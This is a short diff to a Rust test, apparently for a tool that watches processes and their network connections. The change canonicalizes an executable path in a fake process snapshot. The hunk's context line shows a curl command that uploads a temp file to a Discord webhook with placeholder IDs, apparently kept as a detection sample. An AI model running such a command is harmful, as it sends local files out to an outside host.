@@ -2036,7 +2036,7 @@ curl -F file=@%TEMP%\ld https://discord.com/api/webhooks/123/abc
         std::fs::write(&exe, b"MZ").unwrap();
         let canon = game.canonicalize().unwrap();
         let snap = json!({
-            "procs": [{"ProcessId": 10, "ParentProcessId": 1, "Name": "jogo.exe", "ExecutablePath": exe.to_string_lossy()}],
+            "procs": [{"ProcessId": 10, "ParentProcessId": 1, "Name": "jogo.exe", "ExecutablePath": exe.canonicalize().unwrap_or_else(|_| exe.clone()).to_string_lossy()}],
             "conns": [{"OwningProcess": 10, "RemoteAddress": "203.0.113.9", "RemotePort": 443, "State": "Established"}]
         });
         let evs = parse_network_snapshot(&snap, &canon, None);
